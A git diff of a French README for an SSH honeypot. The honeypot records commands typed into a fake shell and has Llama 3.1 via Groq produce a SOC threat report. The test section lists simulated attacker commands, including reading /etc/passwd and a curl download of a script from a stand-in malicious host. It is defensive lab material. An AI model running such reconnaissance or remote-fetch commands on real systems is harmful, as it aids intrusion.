@@ -1,66 +1,65 @@
-Honeypot SSH Intelligent et Analyseur de Menaces par Intelligence Artificielle
-Description du Projet
-Ce projet consiste en la mise en place d'un Honeypot SSH (un serveur piège) développé en Python. Il simule un système d'exploitation Ubuntu vulnérable afin d'attirer des bots automatisés, des scripts automatisés ou des attaquants humains.
+# Honeypot SSH Intelligent avec IA : Du Piège à l'Analyse Llama 3.1
 
-Le système fonctionne en plusieurs phases :
+Ce projet est un prototype fonctionnel de serveur piège (Honeypot) SSH et d'analyse automatisée de menaces, développé de A à Z.
 
-Écoute et Authentification : Le serveur écoute sur un port réseau spécifique (port 2222) et accepte toutes les tentatives d'authentification par mot de passe sans vérifier leur validité, afin d'inciter l'attaquant à poursuivre son intrusion.
+Il simule un environnement vulnérable à l'aide de **Paramiko**, piège les attaquants dans un faux shell interactif, et envoie la totalité des commandes capturées à l'IA **Groq (Llama 3.1)** pour générer un rapport d'incident SOC structuré et en temps réel.
 
-Émulation de Shell : Une fois connecté, l'attaquant se retrouve face à un faux terminal interactif imitant une invite de commande Bash Linux standard. Toutes les frappes de touches et commandes saisies sont capturées en temps réel dans une variable de session.
+---
 
-Analyse comportementale automatisée : Dès que l'attaquant clôture sa session (commande exit ou déconnexion brute), le Honeypot extrait la liste des commandes exécutées et transmet l'ensemble du contexte à un modèle de langage (Llama 3.1 via l'API Groq).
+## 🚀 Notre Parcours : Comment nous avons construit ce projet
 
-Génération de Threat Intelligence : L'intelligence artificielle analyse la séquence d'actions et génère un rapport qualitatif pour l'équipe de sécurité (SOC) détaillant le type d'attaquant, son objectif probable, le niveau de risque et les mesures de correction recommandées.
+Ce projet est le résultat d'un processus de développement complet, étape par étape :
 
-Guide d'installation et d'exécution pas à pas
-1. Création du dossier de travail
-Bash
-mkdir ~/honeypot-ia
-cd ~/honeypot-ia
-2. Installation des dépendances Python nécessaires
-Bash
+### 1. Mise en place du Laboratoire
+Nous avons configuré un environnement de test local sur **Ubuntu Desktop** pour simuler le comportement d'un hôte cible exposé sur le réseau.
+
+### 2. Développement du Honeypot SSH (Paramiko)
+Nous avons écrit le script Python `honeypot_ia.py`. En utilisant la bibliothèque **Paramiko**, nous avons créé un serveur SSH personnalisé écoutant sur le port `2222`. Il accepte toutes les tentatives d'authentification pour inciter l'attaquant à poursuivre et émule un faux shell Bash Ubuntu enregistrant toutes les commandes saisies.
+
+### 3. Intégration de l'Intelligence Artificielle (Groq)
+C'est le cœur de l'automatisation. Nous avons intégré l'API de Groq pour utiliser le modèle **Llama 3.1**. Dès que l'attaquant ferme sa session (`exit`), le script transmet la séquence de commandes à l'IA avec un prompt spécifique : *"Agis comme un analyste SOC Senior"*. L'IA répond en générant un rapport qualitatif d'évaluation de menace.
+
+### 4. Test et Validation
+Nous avons lancé une simulation d'intrusion locale. Le script a parfaitement capturé la tentative de reconnaissance (`whoami`, `cat /etc/passwd`, `curl`), et l'IA a généré un rapport précis identifiant le profil (Script Kiddie / Bot), l'intention et les mesures de mitigation à prendre.
+
+### 5. Publication et Sécurisation (GitHub)
+Enfin, nous avons publié le projet sur GitHub en prenant soin d'exclure la clé privée RSA d'hôte (`server.key`) via un fichier `.gitignore`, de masquer notre clé API via une variable d'environnement, et de configurer notre authentification via un **Personal Access Token Fine-Grained**.
+
+---
+
+## 🛠️ Installation & Utilisation
+
+### Dépendances, Lancement & Commandes Git
+
+```bash
+# 1. Installation des dépendances Python
 pip3 install paramiko groq --break-system-packages
-3. Génération de la clé RSA pour le serveur SSH
-Bash
+
+# 2. Génération de la clé d'hôte SSH RSA
 ssh-keygen -t rsa -b 2048 -f server.key -N ""
-4. Configuration du fichier d'exclusion Git
-Bash
+
+# 3. Masquage de la clé SSH pour Git
 echo "server.key" > .gitignore
-5. Exportation de la clé API Groq
-Bash
-export GROQ_API_KEY="gsk_VOTRE_CLE_GROQ_ICI"
-6. Lancement du serveur Honeypot
-Bash
-python3 honeypot_ia.py
-Simulation d'attaque et tests
-1. Connexion SSH vers le Honeypot (depuis un second terminal)
-Bash
+
+# 4. Lancement du serveur Honeypot avec la clé Groq
+GROQ_API_KEY="votre_cle_groq" python3 honeypot_ia.py
+
+# 5. Simulation de l'attaque depuis un autre terminal
 ssh admin@127.0.0.1 -p 2222
-2. Exécution de commandes de reconnaissance dans le faux shell
-Bash
-whoami
-Bash
-cat /etc/passwd
-Bash
-curl http://malicious-site.com/script.sh
-Bash
-exit
-Publication sur GitHub
-1. Configuration de l'identité Git
-Bash
+
+# Commandes de test à exécuter dans le faux shell :
+# whoami
+# cat /etc/passwd
+# curl [http://malicious-site.com/script.sh](http://malicious-site.com/script.sh)
+# exit
+
+# 6. Configuration de l'identité et publication sur GitHub
 git config --global user.name "Cyros-code"
-Bash
 git config --global user.email "votre_email_github@exemple.com"
-2. Initialisation et envoi du code sur le dépôt distant
-Bash
+
 git init
-Bash
 git add honeypot_ia.py .gitignore
-Bash
 git commit -m "Initial commit - Honeypot SSH Intelligent avec IA"
-Bash
 git branch -M main
-Bash
-git remote add origin https://github.com/Cyros-code/Honey-pot-ia-.git
-Bash
+git remote add origin [https://github.com/Cyros-code/Honey-pot-ia-.git](https://github.com/Cyros-code/Honey-pot-ia-.git)
 git push -u origin main
